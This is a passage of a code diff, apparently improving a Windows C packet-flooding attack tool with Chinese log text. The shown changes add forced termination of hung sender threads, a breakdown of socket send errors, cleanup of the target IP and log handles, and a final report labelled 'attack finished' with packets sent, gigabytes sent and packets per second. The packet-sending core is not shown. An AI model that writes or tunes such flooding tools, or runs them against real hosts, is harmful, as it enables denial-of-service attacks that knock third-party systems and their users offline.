             printf("[%s] %.1f%% | %lld/%lld 包 | %.3f GB | 速率: %.1f pps | 丢弃: %lld | 剩余时间: %.0fs%c",
                    bar, progress, sent, g_config.total_packets, data_gb, rate, dropped, eta,
                    progress_end);
             fflush(stdout);
         }
-        Sleep(500);
     }
 
     SET_STOP();
     if (is_tty) printf("\n");
 
-    WaitForMultipleObjects(g_config.num_threads, threads, TRUE, 5000);
+    // 等待所有线程，卡死的强杀
     for (int i = 0; i < g_config.num_threads; i++) {
-        if (threads[i]) CloseHandle(threads[i]);
+        if (!threads[i]) continue;
+        DWORD rc = WaitForSingleObject(threads[i], JOIN_TIMEOUT_MS);
+        if (rc == WAIT_TIMEOUT) {
+            log_msg("[!] 线程 %d 卡死超过 %dms，强制终止\n", i, JOIN_TIMEOUT_MS);
+            TerminateThread(threads[i], 1);
+        }
+        CloseHandle(threads[i]);
     }
     free(threads);
 
@@ -703,20 +827,29 @@ int main(int argc, char **argv) {
     long long final_sent = GET_SENT();
     long long final_bytes = GET_BYTES();
     long long final_dropped = GET_DROPPED();
+
     log_msg("\n[>] 攻击结束。\n");
-    log_msg("    发送包数: %lld\n", final_sent);
+    log_msg("    发送包数 (内核已接收): %lld\n", final_sent);
     log_msg("    丢弃包数: %lld\n", final_dropped);
     log_msg("    总数据量: %.4f GB\n", (double)final_bytes / (1024.0 * 1024 * 1024));
     log_msg("    耗时: %.2f 秒\n", elapsed);
     if (elapsed > 0.0) {
         log_msg("    平均速率: %.1f pps\n", (double)final_sent / elapsed);
     }
+    log_msg("\n[>] 错误分类:\n");
+    log_msg("    WSAEWOULDBLOCK 重试   : %lld\n", InterlockedCompareExchange64(&err_wouldblock, 0, 0));
+    log_msg("    WSAENETUNREACH (网络) : %lld\n", InterlockedCompareExchange64(&err_net_unreach, 0, 0));
+    log_msg("    WSAEHOSTUNREACH (主机): %lld\n", InterlockedCompareExchange64(&err_host_unreach, 0, 0));
+    log_msg("    WSAENOBUFS (缓冲区满) : %lld\n", InterlockedCompareExchange64(&err_buffer_full, 0, 0));
+    log_msg("    其他                  : %lld\n", InterlockedCompareExchange64(&err_other, 0, 0));
+    log_msg("    注意: 发送包数不是送达确认。\n");
 
 cleanup:
-    if (port_addrs) { free(port_addrs); port_addrs = NULL; }
-    if (g_config.target_ip) { free(g_config.target_ip); g_config.target_ip = NULL; }
-    if (g_config.log_file) { free(g_config.log_file); g_config.log_file = NULL; }
-    if (log_fp) { fclose(log_fp); log_fp = NULL; }
+    if (port_addrs)       { free(port_addrs);       port_addrs = NULL; }
+    if (g_config.target_ip){ free(g_config.target_ip); g_config.target_ip = NULL; }
+    if (g_config.log_file){ free(g_config.log_file); g_config.log_file = NULL; }
+    if (log_fp)           { fclose(log_fp);         log_fp = NULL; }
     WSACleanup();
+    timeEndPeriod(1);
     return 0;
 }
